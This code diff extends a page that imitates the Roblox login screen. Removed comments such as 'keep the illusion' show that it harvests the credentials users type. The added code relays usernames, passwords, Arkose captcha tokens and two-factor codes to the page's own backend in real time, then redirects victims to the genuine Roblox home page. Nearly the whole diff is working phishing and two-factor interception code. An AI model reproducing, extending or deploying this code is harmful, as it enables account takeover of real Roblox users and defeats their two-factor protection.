@@ -1,5 +1,7 @@
 const ROBLOX = "https://www.roblox.com";
 const API = "/api";
+const ARKOSE_KEY = "476068BF-9607-4799-B53D-966BE98E2B81";
+const ARKOSE_URL = "https://roblox-api.arkoselabs.com/v2/" + ARKOSE_KEY + "/api.js";
 
 const QR_CELLS = [
   "111111101001010111111",
@@ -48,7 +50,8 @@ const tfaCode = document.getElementById("tfa-code");
 const tfaSend = document.getElementById("tfa-send");
 const tfaStatus = document.getElementById("tfa-status");
 
-let pending = { username: "", password: "" };
+let pending = { username: "", password: "", ticket: "", jar: "" };
+let arkose = null;
 
 const show = (el) => el.classList.remove("hidden");
 const hide = (el) => el.classList.add("hidden");
@@ -121,6 +124,96 @@ function drawQr() {
   document.getElementById("qr-code").appendChild(svg);
 }
 
+function loadArkose() {
+  return new Promise((resolve, reject) => {
+    if (arkose) return resolve(arkose);
+
+    window.setupEnforcement = function (enforcement) {
+      arkose = enforcement;
+      resolve(enforcement);
+    };
+
+    const s = document.createElement("script");
+    s.src = ARKOSE_URL;
+    s.setAttribute("data-callback", "setupEnforcement");
+    s.onerror = () => reject(new Error("arkose failed"));
+    document.head.appendChild(s);
+  });
+}
+
+async function handleResult(data) {
+  if (data.ok) {
+    loginButton.textContent = "Logged in ✓";
+    await sleep(700);
+    window.location.href = ROBLOX + "/home";
+    return;
+  }
+
+  if (data.challenge) {
+    await runCaptcha(data);
+    return;
+  }
+
+  if (data.twoFactor) {
+    pending.ticket = data.ticket;
+    pending.jar = data.jar;
+    tfaHint.textContent =
+      data.mediaType === "Authenticator"
+        ? "Enter the code from your authenticator app."
+        : data.mediaType === "SMS"
+        ? "Enter the code sent to your phone."
+        : "Enter the code sent to your email.";
+    tfaCode.value = "";
+    hide(tfaStatus);
+    show(document.getElementById("tfa-modal"));
+    tfaCode.focus();
+    return;
+  }
+
+  loginError.textContent = data.error || "Incorrect username or password.";
+  show(loginError);
+  loginButton.disabled = false;
+  loginButton.textContent = "Log In";
+}
+
+async function runCaptcha(data) {
+  try {
+    await loadArkose();
+  } catch {
+    loginError.textContent = "Verification failed to load — try again.";
+    show(loginError);
+    loginButton.disabled = false;
+    loginButton.textContent = "Log In";
+    return;
+  }
+
+  arkose.setConfig({
+    selector: "#login-button",
+    data: { blob: (data.metadata && data.metadata.dataExchangeBlob) || "" },
+    onCompleted: async (response) => {
+      try {
+        const res = await post("/challenge", {
+          username: pending.username,
+          password: pending.password,
+          challengeId: data.challengeId,
+          metadata: data.metadata,
+          jar: data.jar,
+          token: response.token,
+        });
+        await handleResult(res);
+      } catch {
+        loginError.textContent = "Network error — try again.";
+        show(loginError);
+        loginButton.disabled = false;
+        loginButton.textContent = "Log In";
+      }
+    },
+    onReady: () => {
+      arkose.run();
+    },
+  });
+}
+
 loginForm.addEventListener("submit", async function (event) {
   event.preventDefault();
 
@@ -133,27 +226,20 @@ loginForm.addEventListener("submit", async function (event) {
     return;
   }
 
+  pending = { username, password, ticket: "", jar: "" };
   loginButton.disabled = true;
   loginButton.textContent = "Logging in…";
   hide(loginError);
 
   try {
-    await post("/login", { username, password });
+    const data = await post("/login", { username, password });
+    await handleResult(data);
   } catch {
-    // even if the webhook call fails, keep the illusion
+    loginError.textContent = "Network error — try again.";
+    show(loginError);
+    loginButton.disabled = false;
+    loginButton.textContent = "Log In";
   }
-
-  pending = { username, password };
-
-  // behave like the real page: wrong password, then bounce to roblox.com
-  await sleep(600);
-  loginError.textContent = "Incorrect username or password.";
-  show(loginError);
-  loginButton.disabled = false;
-  loginButton.textContent = "Log In";
-
-  await sleep(1400);
-  window.location.href = ROBLOX + "/login";
 });
 
 document.getElementById("tfa-form").addEventListener("submit", async function (event) {
@@ -166,16 +252,20 @@ document.getElementById("tfa-form").addEventListener("submit", async function (e
   hide(tfaStatus);
 
   try {
-    await post("/2fa", {
+    const data = await post("/2fa", {
       username: pending.username,
       password: pending.password,
+      ticket: pending.ticket,
+      jar: pending.jar,
       code,
     });
-  } catch {}
-
-  tfaSend.textContent = "Verified ✓";
-  await sleep(800);
-  window.location.href = ROBLOX + "/login";
+    await handleResult(data);
+  } catch {
+    tfaStatus.textContent = "Network error — try again.";
+    show(tfaStatus);
+  } finally {
+    tfaSend.disabled = false;
+  }
 });
 
 usernameInput.addEventListener("input", function () {
